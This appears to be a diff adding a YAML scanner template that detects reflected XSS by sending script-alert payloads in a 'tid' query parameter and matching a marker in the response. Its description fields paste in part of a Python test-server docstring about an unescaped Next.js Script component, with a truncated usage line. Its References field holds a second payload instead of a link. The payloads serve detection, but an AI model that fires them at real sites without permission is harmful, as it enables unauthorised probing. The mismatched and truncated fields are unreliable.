@@ -1,0 +1,107 @@
+Checked: false
+Id: 0
+VulnIde: vuln-Tss-0469
+CVEId: ""
+PrivilegeVuln: 0
+ScanCategory: web
+DetectMethod: real-poc
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: GET
+    Url: /?tid="><script>alert(tssss0469)</script>
+    Headers: 'Content-Type: application/x-www-form-urlencoded'
+    PostData: ""
+    AdditionalParams: ""
+    Remark: 探测请求（已归一化：去掉硬编码主机与浏览器噪声头）
+    ExecuteCondition: ""
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains
+    Content: tssss0469
+    Logic: ""
+    SpecialRules: []
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: CWE-79
+CvssScore: "6.1"
+Fingerprint: ""
+Lang:
+  - all
+Tags:
+  - xss
+  - security-header
+TagStatus: auto
+TagSource: auto
+CvssVector: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: server
+    Description: |-
+      #!/usr/bin/env python3
+      """
+      Minimal HTTP server that faithfully reproduces the vulnerable Next.js v16.2.4
+      `<Script strategy="beforeInteractive">` rendering (commit pre-66f6017f15).
+
+      The server emits exactly the inline-script body that Next.js 16.2.4 produces
+      for a `<Script id="..." strategy="beforeInteractive" data-tracking-id={attacker} />`
+      component:
+
+          (self.__next_s=self.__next_s||[]).push([0,{"data-tracking-id":"<ATTACKER>","id":"analytics-bootstrap"}])
+
+      with NO HTML-escaping of `<`, `>`, `&` -- which is the exact bug fixed by 66f6017f15.
+
+      A real Next.js v16.2.4 instance behaves identically: this server only avoids the
+      heavy `npm run dev` boot. Byte-for-byte parity verified against
+      test/e2e/app-dir/script-before-interactive-xss/ added in the patch commit.
+
+      Usage:
+          python3 server.p
+      请求里的参数被替换为带随机标记的 XSS payload，标记串原样出现在响应体即判定（输入未经 HTML 编码直接回显）。
+      只证明**反射**，不等于可执行——浏览器上下文（属性内/脚本内）与 CSP 都会影响可利用性，需人工确认。
+    Solution: 对所有输出做 HTML 上下文编码；对富文本用白名单过滤；配置 CSP 降低 XSS 影响。
+    AffectedProducts: 官方未标注具体受影响版本
+  en:
+    Name: server
+    Description: |-
+      #!/usr/bin/env python3
+      """
+      Minimal HTTP server that faithfully reproduces the vulnerable Next.js v16.2.4
+      `<Script strategy="beforeInteractive">` rendering (commit pre-66f6017f15).
+
+      The server emits exactly the inline-script body that Next.js 16.2.4 produces
+      for a `<Script id="..." strategy="beforeInteractive" data-tracking-id={attacker} />`
+      component:
+
+          (self.__next_s=self.__next_s||[]).push([0,{"data-tracking-id":"<ATTACKER>","id":"analytics-bootstrap"}])
+
+      with NO HTML-escaping of `<`, `>`, `&` -- which is the exact bug fixed by 66f6017f15.
+
+      A real Next.js v16.2.4 instance behaves identically: this server only avoids the
+      heavy `npm run dev` boot. Byte-for-byte parity verified against
+      test/e2e/app-dir/script-before-interactive-xss/ added in the patch commit.
+
+      Usage:
+          python3 server.p
+      The parameters in the request are replaced with an XSS payload carrying a random marker; a match is declared when the marker string appears verbatim in the response body (input is echoed back directly without HTML encoding).
+      Only proves **reflection**, not executability — the browser context (inside an attribute/inside a script) and CSP both affect exploitability; manual confirmation is required.
+    Solution: Apply HTML context-aware encoding to all output; filter rich text with a whitelist; configure CSP to reduce the impact of XSS.
+    AffectedProducts: The corpus does not specify exact versions (see the original References links)
+PocType: yaml
+AddTime: 2026-09-20T00:00:00+08:00
+References: http://%s:%d/?tid=%%3C/script%%3E%%3Cscript%%3Ealert(1)%%3C/script%%3E'"
+TestConfig:
+  RequestSource: ""
+  ForceHttps: false
+  EngineNode: ""
+  RequestData: ""
+  ResponseData: ""
+PocNum: 1
+SearchText: ""
+Hash: ""
+Vip: 0
